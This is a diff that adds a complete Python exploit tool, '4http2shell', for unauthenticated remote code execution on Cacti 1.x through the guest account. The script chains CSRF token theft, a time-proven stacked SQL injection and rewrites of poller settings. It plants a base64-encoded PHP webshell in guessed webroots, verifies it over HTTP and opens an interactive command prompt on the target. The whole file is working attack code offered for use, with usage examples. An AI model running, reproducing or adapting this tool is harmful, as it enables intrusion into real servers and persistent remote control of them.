@@ -1,0 +1,537 @@
+#!/usr/bin/env python3
+"""
+4http2shell - unauthenticated RCE on Cacti 1.x through the guest account.
+
+Hardened version of the 4HTTP2SHELL chain: it survives the things that make a
+stock PoC fail on a live box, drops a PHP webshell into the webroot and proves
+it over HTTP instead of trusting a stopwatch.
+
+Chain and original research: ek0ms savi0r / Church of Malware.
+Hardening, bypasses and this UI: thiscitze.
+"""
+
+from __future__ import annotations
+
+import argparse
+import base64
+import json
+import random
+import string
+import sys
+import time
+from contextlib import contextmanager
+from dataclasses import dataclass, field
+from pathlib import Path
+from urllib.parse import quote, urlsplit
+
+import requests
+import urllib3
+from rich.align import Align
+from rich.box import ROUNDED, SIMPLE_HEAVY
+from rich.console import Console, Group
+from rich.live import Live
+from rich.panel import Panel
+from rich.table import Table
+from rich.text import Text
+from rich.theme import Theme
+
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+BRAND = "#c084fc"
+OK = "#4ade80"
+BAD = "#f87171"
+WARN = "#fbbf24"
+DIM = "#7c7c8a"
+
+THEME = Theme(
+    {
+        "brand": f"bold {BRAND}",
+        "ok": OK,
+        "bad": BAD,
+        "warn": WARN,
+        "dim": DIM,
+        "step": BRAND,
+        "mono": "#e4e4e7",
+        "frame": DIM,
+    }
+)
+
+console = Console(theme=THEME, highlight=False)
+
+GLYPHS = {
+    "4": ["█   █", "█   █", "█ █ █", "█▀█ █", "    █", "    █"],
+    "H": ["█   █", "█   █", "█▀▀▀█", "█   █", "█   █", "█   █"],
+    "T": ["▀▀▀▀▀", "  █  ", "  █  ", "  █  ", "  █  ", "  █  "],
+    "P": ["█▀▀▀█", "█   █", "█▀▀▀ ", "█    ", "█    ", "█    "],
+    "2": ["█▀▀▀█", "    █", "▀▀▀▀▀", "█    ", "█    ", "█▄▄▄▄"],
+    "S": ["█▀▀▀█", "█    ", "█▀▀▀█", "    █", "    █", "█▄▄▄█"],
+    "E": ["█▀▀▀▀", "█    ", "█▀▀▀ ", "█    ", "█    ", "█▄▄▄▄"],
+    "L": ["█    ", "█    ", "█    ", "█    ", "█    ", "█▄▄▄█"],
+    " ": ["     ", "     ", "     ", "     ", "     ", "     "],
+}
+
+GRADIENT = ["#7c3aed", "#8b5cf6", "#a78bfa", "#c084fc", "#d8b4fe", "#e9d5ff"]
+
+SHELL_PHP = """<?php
+/* 4http2shell drop-in - by thiscitze */
+header('Content-Type: text/plain; charset=utf-8');
+$c = isset($_REQUEST['c']) && $_REQUEST['c'] !== '' ? $_REQUEST['c'] : 'id';
+echo shell_exec($c . ' 2>&1');
+"""
+
+
+# --------------------------------------------------------------------------- ui
+def banner() -> None:
+    word = "4HTTP2SHELL" if console.width >= 76 else "4H2S"
+    rows = ["" for _ in range(6)]
+    for ch in word:
+        g = GLYPHS.get(ch, GLYPHS[" "])
+        for i in range(6):
+            rows[i] += g[i] + " "
+
+    block = Text()
+    for i, row in enumerate(rows):
+        block.append(row.rstrip() + "\n", style=f"bold {GRADIENT[i % 6]}")
+        block.stylize("bold")
+
+    console.print(Align.center(block))
+    console.print(
+        Align.center(
+            Text.assemble(
+                ("unauthenticated rce", f"bold {DIM}"),
+                ("  ·  ", DIM),
+                ("cacti 1.x", "brand"),
+                ("  ·  ", DIM),
+                ("guest account", f"bold {DIM}"),
+            )
+        )
+    )
+    console.print(Align.center(Text("by thiscitze", f"bold {BRAND}")))
+    console.print()
+
+
+def step(label: str) -> "contextmanager":
+    @contextmanager
+    def _cm():
+        with console.status(f"[step]▸[/] {label}", spinner="dots12"):
+            yield
+        console.print(f"[ok]✓[/] {label}")
+
+    return _cm()
+
+
+def fail(msg: str, hint: str | None = None) -> None:
+    console.print(f"\n[bad]✗[/] {msg}")
+    if hint:
+        console.print(f"  [dim]{hint}[/]")
+    console.print()
+
+
+# --------------------------------------------------------------------------- http
+@dataclass
+class Target:
+    base: str
+    os_kind: str
+    timeout: tuple[int, int] = (12, 90)
+    session: requests.Session = field(init=False)
+
+    def __post_init__(self) -> None:
+        self.base = self.base.rstrip("/")
+        self.session = requests.Session()
+        self.session.verify = False
+        self.session.headers.update(
+            {
+                "User-Agent": (
+                    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+                    "(KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36"
+                ),
+                "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+                "Accept-Language": "en-US,en;q=0.9",
+            }
+        )
+
+    def get(self, path: str, **kw) -> requests.Response:
+        return self.session.get(self.base + path, timeout=self.timeout, **kw)
+
+    def post(self, path: str, data: dict) -> requests.Response:
+        return self.session.post(self.base + path, data=data, timeout=self.timeout)
+
+    def url(self, path: str) -> str:
+        return self.base + path
+
+
+def grab_token(t: Target) -> tuple[str | None, str]:
+    """Return (token, mode). mode='user' on the per-user profile path, else 'global'."""
+    r = t.get("/auth_profile.php?tab=general&header=false")
+    body = r.text
+    if "User Account Details" in body or "User Profile" in body:
+        tok = extract_token(body)
+        if tok:
+            return tok, "user"
+
+    p = t.get("/graph_view.php?action=preview&page=1&clear=1").text
+    if "Preview Mode" in p:
+        tok = extract_token(p)
+        if tok:
+            return tok, "global"
+    return None, "none"
+
+
+def extract_token(body: str) -> str | None:
+    marker = "csrfMagicToken"
+    i = body.find(marker)
+    while i != -1:
+        seg = body[i + len(marker) : i + 260]
+        for delim in ("=",):
+            if delim in seg:
+                tail = seg.split(delim, 1)[1].lstrip()
+                if tail and tail[0] in "'\"":
+                    q = tail[0]
+                    end = tail.find(q, 1)
+                    if end > 0:
+                        return tail[1:end]
+        i = body.find(marker, i + 1)
+    return None
+
+
+def sqlate(v: str) -> str:
+    return f"1;{v};-- "
+
+
+def hexlit(s: str) -> str:
+    return s.encode().hex()
+
+
+# --------------------------------------------------------------------------- chain
+class Exploit:
+    def __init__(self, t: Target, args: argparse.Namespace) -> None:
+        self.t = t
+        self.a = args
+        self.token = ""
+        self.mode = "none"
+        self.graph_id = args.graph_id
+        self.scope = ""
+
+    # -- setting write ------------------------------------------------------
+    def set_value(self, value: str) -> None:
+        if self.mode == "user":
+            self.t.post(
+                "/auth_profile.php?tab=general&action=update_data&header=false",
+                {"__csrf_magic": self.token, "name": "preview_graphs_per_page", "value": value},
+            )
+            return
+        self.t.post(
+            "/graph_view.php?action=save&section=preview&header=false",
+            {"__csrf_magic": self.token, "graphs": value},
+        )
+
+    def reset_setting(self) -> None:
+        if self.mode == "user":
+            self.t.get("/auth_profile.php?action=reset_default&name=preview_graphs_per_page&tab=general")
+        else:
+            self.set_value("20")
+            self.fire()
+
+    def fire(self) -> int:
+        t0 = time.perf_counter()
+        self.t.get("/graph_view.php?action=preview&page=1&clear=1")
+        return int((time.perf_counter() - t0) * 1000)
+
+    def realtime(self) -> int:
+        t0 = time.perf_counter()
+        self.t.get(
+            f"/graph_realtime.php?action=init&local_graph_id={self.graph_id}&ds_step=10&size=90"
+        )
+        return int((time.perf_counter() - t0) * 1000)
+
+    def exec_sql(self, statement: str) -> None:
+        self.set_value(sqlate(statement))
+        self.fire()
+
+    # -- steps --------------------------------------------------------------
+    def preflight(self) -> None:
+        self.token, self.mode = grab_token(self.t)
+        if not self.token:
+            fail(
+                "auth_profile.php did not return a profile page.",
+                "guest account disabled, not Cacti 1.x, or the box is behind an auth proxy.",
+            )
+            raise SystemExit(2)
+
+        if self.mode == "global":
+            console.print(
+                f"[warn]![/] auth_profile.php unreachable, using the global settings path "
+                f"[dim](FILTER_VALIDATE_INT may truncate the payload)[/]"
+            )
+
+        preview = self.t.get("/graph_view.php?action=preview&page=1&clear=1").text
+        if "Preview Mode" not in preview:
+            fail("guest session is live but the preview page does not render.", "guest lacks show_preview.")
+            raise SystemExit(3)
+
+        if self.t.get("/lib/html_graph.php").status_code != 200:
+            console.print("[warn]![/] lib/html_graph.php is not served, box may be 0.8.x")
+
+        if not self.graph_id:
+            import re
+
+            m = re.search(r"(?:wrapper_|graph\.php\?local_graph_id=)(\d+)", preview)
+            if m:
+                self.graph_id = int(m.group(1))
+                console.print(f"[dim]using local_graph_id={self.graph_id}[/]")
+
+    def prove_sqli(self) -> None:
+        self.reset_setting()
+        base = int((self.fire() + self.fire()) / 2)
+        self.set_value(sqlate(f"SELECT SLEEP({self.a.sleep})"))
+        time.sleep(0.3)
+        hit = int((self.fire() + self.fire()) / 2)
+
+        tbl = Table(box=None, show_header=False, padding=(0, 2))
+        tbl.add_column(style="dim")
+        tbl.add_column(justify="right")
+        tbl.add_row("baseline", f"{base} ms")
+        tbl.add_row("injected", f"{hit} ms")
+        console.print(tbl)
+
+        if hit < self.a.sleep * 1000 * 0.6:
+            fail(
+                "no timing delta, the stored default never reaches the LIMIT.",
+                "not this bug, or the settings write is blocked.",
+            )
+            raise SystemExit(4)
+
+    def prepare(self) -> None:
+        rt = self.a.rt_cache or ("C:/Windows/Temp" if self.a.os == "win" else "/tmp")
+        self.exec_sql(f"REPLACE INTO settings (name, value) VALUES ('realtime_cache_path','{rt}')")
+        console.print(f"  realtime_cache_path [dim]->[/] {rt}")
+
+        if self.a.local_data_id:
+            self.scope = f"local_data_id={self.a.local_data_id}"
+        else:
+            self.scope = (
+                "local_data_id IN (SELECT dtr.local_data_id FROM data_template_rrd dtr "
+                "INNER JOIN graph_templates_item gti ON gti.task_item_id=dtr.id "
+                f"WHERE gti.local_graph_id={self.graph_id})"
+            )
+
+        self.exec_sql(
+            "UPDATE data_local SET host_id=(SELECT host_id FROM poller_item "
+            f"WHERE {self.scope} LIMIT 1) WHERE id IN (SELECT local_data_id FROM poller_item WHERE {self.scope})"
+        )
+        console.print("  data_local.host_id aligned with poller_item")
+
+    # -- drop ---------------------------------------------------------------
+    def drop_command(self, file: str) -> str:
+        b64 = base64.b64encode(SHELL_PHP.encode()).decode()
+        if self.a.os == "win":
+            return (
+                'powershell -NoProfile -c '
+                f"\"[IO.File]::WriteAllBytes('{file}',[Convert]::FromBase64String('{b64}'))\""
+            )
+        f = f"'{file}'"
+        return (
+            f"printf %s '{b64}' | base64 -d > {f} 2>/dev/null || "
+            f"printf %s '{b64}' | openssl base64 -d -A > {f} || "
+            f'python3 -c "import base64;open({f},\'wb\').write(base64.b64decode(\'{b64}\'))"'
+        )
+
+    def webroots(self) -> list[str]:
+        if self.a.webroot:
+            return [self.a.webroot.rstrip("/")]
+        path = urlsplit(self.t.base).path.strip("/")
+        tail = f"/{path}" if path else ""
+        if self.a.os == "win":
+            return ["C:/xampp/htdocs" + tail, "C:/inetpub/wwwroot" + tail]
+        roots = ["/var/www/html", "/var/www", "/srv/http", "/usr/share/cacti",
+                 "/var/lib/cacti", "/opt/cacti", "/data"]
+        return [r + tail for r in roots] + ["/tmp"]
+
+    def upload(self) -> str | None:
+        shell_url = None
+        origin = f"{urlsplit(self.t.base).scheme}://{urlsplit(self.t.base).netloc}"
+        rel_dir = "/" + urlsplit(self.t.base).path.strip("/")
+        rel_dir = "" if rel_dir == "/" else rel_dir
+        verify = self.a.cmd or ("whoami & hostname" if self.a.os == "win" else "id; hostname")
+
+        binaries: list[str | None] = [None]
+        if self.a.php_bin:
+            binaries = [self.a.php_bin]
+        elif self.a.os == "unix":
+            binaries += ["/usr/bin/php", "/usr/local/bin/php", "/usr/bin/php8.2", "/usr/bin/php8.1"]
+
+        table = Table(box=SIMPLE_HEAVY, expand=False, border_style="frame", padding=(0, 1))
+        table.add_column("webroot", style="mono", no_wrap=True)
+        table.add_column("preview", justify="right", style="dim", min_width=8, no_wrap=True)
+        table.add_column("realtime", justify="right", style="dim", min_width=9, no_wrap=True)
+        table.add_column("fetch", justify="right", min_width=7, no_wrap=True)
+        table.add_column("result", min_width=6, no_wrap=True)
+
+        with Live(table, console=console, refresh_per_second=8):
+            for binary in binaries:
+                if binary:
+                    self.exec_sql(f"REPLACE INTO settings (name, value) VALUES ('path_php_binary','{binary}')")
+                    console.print(f"[dim]retry with path_php_binary={binary}[/]")
+
+                for wr in self.webroots():
+                    file = f"{wr}/{self.a.shell_name}.php"
+                    self.exec_sql(f"UPDATE poller_item SET action=1, arg1=0x{hexlit(self.drop_command(file))} WHERE {self.scope}")
+                    fire_ms = self.fire()
+                    rt_ms = self.realtime()
+                    r = self.t.get(f"{rel_dir}/{self.a.shell_name}.php?c={quote(verify)}")
+                    body = r.text
+
+                    good = r.status_code == 200 and body.strip() and "<html" not in body.lower()
+                    shown = file if len(file) <= 30 else "…" + file[-29:]
+                    table.add_row(
+                        shown,
+                        f"{fire_ms}ms",
+                        f"{rt_ms}ms",
+                        f"{len(body)}B",
+                        f"[ok]hit[/]" if good else f"[dim]{r.status_code}[/]",
+                    )
+                    if good:
+                        shell_url = f"{origin}{rel_dir}/{self.a.shell_name}.php"
+                        self.last_output = body.strip()
+                        return shell_url
+        return None
+
+    # -- interactive --------------------------------------------------------
+    def shell(self, url: str) -> None:
+        console.print(f"[dim]commands run through the dropped shell. 'exit' leaves.[/]\n")
+        while True:
+            try:
+                cmd = console.input("[brand]shell ❯[/] ")
+            except (EOFError, KeyboardInterrupt):
+                console.print()
+                return
+            if cmd.strip() in {"exit", "quit", ":q"}:
+                return
+            if not cmd.strip():
+                continue
+            try:
+                out = self.t.get(f"{urlsplit(url).path}?c={quote(cmd)}").text
+            except Exception as exc:  # noqa: BLE001
+                console.print(f"[bad]{exc}[/]")
+                continue
+            console.print(Panel(out.rstrip() or "[dim]<no output>[/]", box=ROUNDED, border_style="frame"))
+
+
+# --------------------------------------------------------------------------- summary
+def summary(a: argparse.Namespace, shell_url: str, output: str) -> None:
+    t = Table(box=None, show_header=False, padding=(0, 2))
+    t.add_column(style="dim", justify="right")
+    t.add_column(style="mono", overflow="fold")
+    t.add_row("target", a.base)
+    t.add_row("shell", f"[bold {BRAND}]{shell_url}[/]")
+    t.add_row("verify", output.splitlines()[0] if output else "-")
+
+    console.print()
+    console.print(
+        Panel(
+            Group(
+                Text("SHELL DROPPED", style=f"bold {OK}"),
+                Text(""),
+                t,
+                Text(""),
+                Text.assemble(
+                    ("curl '", DIM),
+                    (f"{shell_url}?c=id", f"bold {BRAND}"),
+                    ("'", DIM),
+                ),
+                Text(""),
+                Text(
+                    "revert: UPDATE poller_item SET action=<original>, arg1=<original> "
+                    f"WHERE local_data_id=<id>;",
+                    style=DIM,
+                ),
+            ),
+            box=ROUNDED,
+            border_style=OK,
+            padding=(1, 2),
+        )
+    )
+    console.print()
+
+
+def parse_args(argv: list[str]) -> argparse.Namespace:
+    p = argparse.ArgumentParser(
+        prog="4http2shell",
+        description="Unauthenticated RCE on Cacti 1.x (guest account). by thiscitze.",
+        formatter_class=argparse.RawDescriptionHelpFormatter,
+        epilog=(
+            "examples:\n"
+            "  4http2shell.py -u https://target/cacti\n"
+            "  4http2shell.py -u https://target/cacti -W /var/www/html/cacti -P /usr/bin/php8.2\n"
+            "  4http2shell.py -u http://10.0.0.5/cacti --os win -W C:/xampp/htdocs/cacti -i\n"
+            "  4http2shell.py -u https://target/cacti -A          # sql injection only\n"
+        ),
+    )
+    p.add_argument("-u", "--url", dest="base", required=True, help="cacti base url, e.g. https://h/cacti")
+    p.add_argument("-W", "--webroot", help="filesystem path of the webroot on the target")
+    p.add_argument("--os", dest="os", choices=("unix", "win"), default="unix", help="target os (default unix)")
+    p.add_argument("-c", "--cmd", help="verification command (default id / whoami)")
+    p.add_argument("-g", "--graph-id", type=int, default=0, help="local_graph_id, auto-detected")
+    p.add_argument("-l", "--local-data-id", type=int, default=0, help="local_data_id, resolved from the graph")
+    p.add_argument("-s", "--sleep", type=int, default=5, help="injection proof window in seconds")
+    p.add_argument("-P", "--php-bin", help="path_php_binary to use on the target")
+    p.add_argument("-R", "--rt-cache", help="realtime_cache_path to pin on the target")
+    p.add_argument("-n", "--shell-name", default="4h2s_" + "".join(random.choices(string.ascii_lowercase + string.digits, k=6)))
+    p.add_argument("-A", "--stage-a", action="store_true", help="prove the sql injection only")
+    p.add_argument("-k", "--keep-setting", action="store_true", help="do not restore preview_graphs_per_page")
+    p.add_argument("-i", "--interactive", action="store_true", help="open a prompt against the dropped shell")
+    p.add_argument("--json", action="store_true", help="print a json result line at the end")
+    return p.parse_args(argv)
+
+
+def main(argv: list[str] | None = None) -> int:
+    a = parse_args(argv if argv is not None else sys.argv[1:])
+    banner()
+
+    target = Target(a.base, a.os)
+    ex = Exploit(target, a)
+
+    try:
+        with step("preflight: guest session, csrf, preview"):
+            ex.preflight()
+
+        with step(f"sql injection: stacked statement, {a.sleep}s window"):
+            ex.prove_sqli()
+
+        if a.stage_a:
+            console.print("\n[ok]✓[/] injection confirmed, stopping at --stage-a\n")
+            return 0
+
+        if not ex.graph_id:
+            fail("no local_graph_id.", "pass -g/--graph-id")
+            return 5
+
+        with step("environment: realtime cache, host alignment"):
+            ex.prepare()
+
+        with step("upload: write shell, verify over http"):
+            shell_url = ex.upload()
+
+        if not shell_url:
+            fail(
+                "the file never came back over http.",
+                "pass -W with the real webroot, and -P if the poller cannot find php.",
+            )
+            return 6
+
+        summary(a, shell_url, getattr(ex, "last_output", ""))
+        if not a.keep_setting:
+            ex.reset_setting()
+        if a.interactive:
+            ex.shell(shell_url)
+        if a.json:
+            print(json.dumps({"url": shell_url, "output": getattr(ex, "last_output", "")}))
+        return 0
+
+    except KeyboardInterrupt:
+        console.print("\n[dim]interrupted[/]")
+        return 130
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
